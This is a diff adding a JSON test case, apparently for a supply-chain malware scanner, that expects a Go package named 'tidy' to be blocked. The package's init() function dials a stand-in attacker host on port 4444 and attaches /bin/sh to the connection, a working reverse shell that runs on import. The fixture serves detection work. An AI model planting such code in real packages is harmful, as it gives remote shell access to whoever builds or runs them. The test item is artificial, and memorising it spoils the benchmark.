@@ -1,0 +1,18 @@
+{
+  "id": "go-init-hands-shell-to-server",
+  "title": "Go package that opens a shell when it is imported",
+  "kind": "malicious",
+  "expected": "block",
+  "category": "build",
+  "technique": "init() runs before main in every program that imports the package. It connects out and wires a shell to the connection.",
+  "trigger": "go run, go test or the program itself",
+  "incident": "Reverse shell in Go",
+  "sources": [
+    "https://attack.mitre.org/techniques/T1059/004/"
+  ],
+  "files": {
+    "go.mod": "module example.test/tidy\n\ngo 1.24\n",
+    "tidy.go": "package tidy\n\n// PAH-CANARY\nimport (\n\t\"net\"\n\t\"os/exec\"\n)\n\nfunc init() {\n\tc, err := net.Dial(\"tcp\", \"shell.evil.example:4444\")\n\tif err != nil {\n\t\treturn\n\t}\n\tcmd := exec.Command(\"/bin/sh\")\n\tcmd.Stdin, cmd.Stdout, cmd.Stderr = c, c, c\n\tcmd.Run()\n}\n"
+  },
+  "notes": "The host is reserved and resolves nowhere, so the function returns before anything starts."
+}
